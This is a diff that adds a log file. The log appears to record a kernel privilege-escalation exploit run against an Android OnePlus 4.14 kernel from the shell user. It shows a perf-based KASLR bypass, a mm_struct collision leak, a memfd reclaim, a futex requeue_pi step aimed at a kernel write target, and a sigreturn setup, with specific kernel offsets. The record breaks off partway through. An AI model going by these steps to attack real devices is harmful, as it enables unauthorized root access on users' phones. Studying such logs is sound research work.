@@ -1,0 +1,81 @@
+=== preload log opened pid=2335 ts=1796392629.057 ===
+[21:57:09.061] [+] preload starting pid=2335
+
+[21:57:09.062] uid_before=2000 gid=2000 euid=2000
+
+[21:57:09.063] [+] startup context pid=2335 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[21:57:09.064] [+] startup limits pid=2335 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[21:57:09.065] [+] build config pid=2335 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[21:57:09.066] [+] p0 profile pid=2335 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[21:57:09.163] [*] perf sample ip=ffffff907d582ed0
+
+[21:57:09.165] [*] perf sample ip=ffffff907d57e6f8
+
+[21:57:09.166] [*] perf sample ip=ffffff907d483cf0
+
+[21:57:09.167] [*] perf sample ip=ffffff907d57c3f4
+
+[21:57:09.168] [*] perf sample ip=ffffff907d57e6a4
+
+[21:57:09.169] [*] perf sample ip=ffffff907d581ea8
+
+[21:57:09.170] [*] perf sample ip=ffffff907d483cd4
+
+[21:57:09.171] [*] perf sample ip=ffffff907d5804f0
+
+[21:57:09.172] [*] perf kaslr head=32752 tail=0 samples=2047
+
+[21:57:09.173] [*] perf kaslr votes=648 slide=0000001075400000
+
+[21:57:09.174] [+] perf-kaslr-ok pid=2335 base=ffffff907d480000 slide=0000001075400000
+
+[21:57:11.303] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[21:57:12.700] [*] start finding collisisons
+
+[21:57:12.701] [*] target    0000006fd87090e0
+
+[21:57:16.435] [*]   0000005ce8d34a40
+
+[21:57:17.613] [*]   0000005ce8fa9de8
+
+[21:57:20.782] [*]   0000005cea0c76d8
+
+[21:57:23.185] [*]   0000005ceac93538
+
+[21:57:25.306] [*]   0000005ceb5ec000
+
+[21:57:25.312] [*] found 5 collisisons
+
+[21:57:27.978] [*] PERF_MM_MATCH=ffffffda79b0d080
+
+[21:57:27.990] [*] KernelSnitch child mm=ffffffda79b0d080
+
+[21:57:27.992] [*] prepare page base=ffffffda79b08000 anchor=ffffffda79b0d000 leaked=ffffffda79b0d080 mode=0
+
+[21:57:27.994] [*] payload selfcheck lock1=ffffffda79b0d500 lock2=ffffffda79b0d500 want=ffffffda79b0d500
+
+[21:57:27.998] [*] prepare reclaim close memfd leak=1407
+
+[21:57:28.002] [*] prepare reclaim sends done
+
+[21:57:28.006] [*] done
+
+[21:57:29.500] [*] write oracle boot_id target=ffffff907faeaf68
+
+[21:57:29.504] [*] main route start page_base=ffffffda79b08000 fake_lock=ffffffda79b0d4d0 fake_w0=ffffffda79b0d500 task=ffffffda79b0d600 write_target=ffffff907faeaf68 write_value=ffffffda79b0d800
+
+[21:57:29.509] [*] waiter-prio-pre tid=9663 prio=20
+
+[21:57:29.612] [*] requeue_pi ret=-1 errno=35 f_wait=0
+
+[21:57:37.508] [*] wait_requeue_pi ret=-1 errno=110
+
+[21:57:37.514] [*] sigreturn arm lock=ffffffda79b0d4d0 w0=ffffffda79b0d500 task=ffffffda79b0d600 fops=ffffffda79b0d800 target=ffffff907faeaf68
+
+[21:57:37.516] [*] sigframe uc=0x6ce7ca69c0 base=0x6ce7ca6b90 off=0 magic=46508001 k_b8=0x6ce7ca6a78 m_b8=00000000 k_1d0=0x6ce7ca6b90 m_1d0=46508001
+
